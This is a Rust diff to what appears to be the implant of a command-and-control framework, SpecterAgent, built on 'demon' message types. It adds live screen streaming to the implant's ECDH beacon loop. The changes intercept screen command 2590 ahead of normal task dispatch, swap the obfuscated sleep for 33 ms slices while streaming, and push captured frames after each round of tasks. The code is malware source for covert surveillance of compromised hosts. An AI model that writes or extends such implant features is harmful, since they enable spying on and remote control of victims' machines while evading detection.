@@ -3,6 +3,7 @@ use red_cell_common::demon::{DemonCommand, DemonMessage, DemonPackage};
 use tracing::{info, warn};
 
 use super::SpecterAgent;
+use super::screen_bridge::ScreenTransport;
 use crate::dispatch::{self, DispatchResult};
 use crate::ecdh::{
     EcdhSession, decode_listener_pub_key, perform_registration, send_session_packet,
@@ -81,7 +82,7 @@ impl SpecterAgent {
     }
 
     /// ECDH-mode single-package callback (for responses to dispatched tasks).
-    async fn ecdh_send_raw_callback(
+    pub(super) async fn ecdh_send_raw_callback(
         &mut self,
         command_id: u32,
         request_id: u32,
@@ -108,7 +109,8 @@ impl SpecterAgent {
             }
 
             let delay = self.compute_sleep_delay();
-            crate::sleep_obf::obfuscated_sleep(delay, self.config.sleep_technique).await;
+            // 推流期间改走 33 ms 切片，未推流时保持原混淆睡眠。
+            self.sleep_with_stream(delay, ScreenTransport::Ecdh).await;
 
             let message = match self.ecdh_checkin_and_get_job().await {
                 Ok(m) => m,
@@ -123,6 +125,15 @@ impl SpecterAgent {
             };
 
             for package in &message.packages {
+                // 2590 必须先于 dispatch 拦截：dispatch 不认识它，会回错误响应。
+                if self.handle_screen_command(
+                    package.command_id,
+                    package.request_id,
+                    &package.payload,
+                ) {
+                    continue;
+                }
+
                 let result = dispatch::dispatch(
                     package,
                     &mut self.config,
@@ -172,6 +183,9 @@ impl SpecterAgent {
                 }
             }
             self.job_store.reap_dead();
+
+            // 任务处理耗时可能超过一个采集周期，这里补推一拍，避免画面停顿。
+            self.pump_and_send_screen(ScreenTransport::Ecdh).await;
         }
     }
 
